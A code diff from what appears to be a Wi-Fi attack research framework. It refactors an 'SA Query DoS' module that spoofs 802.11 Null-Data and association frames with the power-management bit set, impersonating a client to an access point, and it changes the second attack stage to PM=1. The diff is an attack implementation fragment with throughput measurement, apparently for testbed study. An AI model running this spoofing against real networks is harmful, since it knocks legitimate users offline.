@@ -1,10 +1,10 @@
 #include "attacks/DoS_soft/sa_query_dos/sa_query_dos.h"
 #include <chrono>
 #include <filesystem>
+#include "net_parser/dot11/data.h"
 #include "net_parser/dot11/dot11_defs.h"
 #include "attacks/components/setup_connections.h"
 #include "attacks/mc_mitm/MonitorSocket.h"
-#include "attacks/mc_mitm/wifi_util.h"
 #include "interrupt.h"
 #include "logger/error_log.h"
 #include "logger/log.h"
@@ -59,12 +59,7 @@ void send_null_ps(RunStatus &rs, const bool power_save) {
 	const MacAddr ap_mac = rs.get_actor("ap").get(SK::permanent_mac);
 	const MacAddr client_mac = rs.get_actor("client").get(SK::mac);
 	const MonitorSocket sock(attacker->get(SK::iface), attacker[SK::netns]);
-	Dot11Data frame(tins_mac(ap_mac), tins_mac(client_mac));
-	frame.addr3(tins_mac(ap_mac));
-	frame.to_ds(1);
-	frame.from_ds(0);
-	frame.subtype(dot11::DATA_NULL);
-	frame.power_mgmt(power_save ? 1 : 0);
+	const auto frame = dot11::make_null_data_to_ap(ap_mac, client_mac, power_save);
 	log(LogLevel::INFO, "SA Query DoS: spoofed Null-Data PM={}", power_save ? 1 : 0);
 	sock.send(frame, attacker->get_channel());
 }
@@ -143,8 +138,8 @@ void run_attack(RunStatus &rs) {
 	log(LogLevel::INFO, "SA Query DoS: stage 1 (PM=1, trigger SA Query)");
 	send_assoc(rs, assoc_tmpl, true);
 	interruptible_sleep(milliseconds(sa_timeout));
-	log(LogLevel::INFO, "SA Query DoS: stage 2 (PM=0, re-associate after SA Query timeout)");
-	send_assoc(rs, assoc_tmpl, false);
+	log(LogLevel::INFO, "SA Query DoS: stage 2 (PM=1, re-associate after SA Query timeout)");
+	send_assoc(rs, assoc_tmpl, true);
 	interruptible_sleep(milliseconds(500));
 	const int iperf_time = cfg.value("iperf_time_sec", 10);
 	if(cfg.value("iperf", false)) {
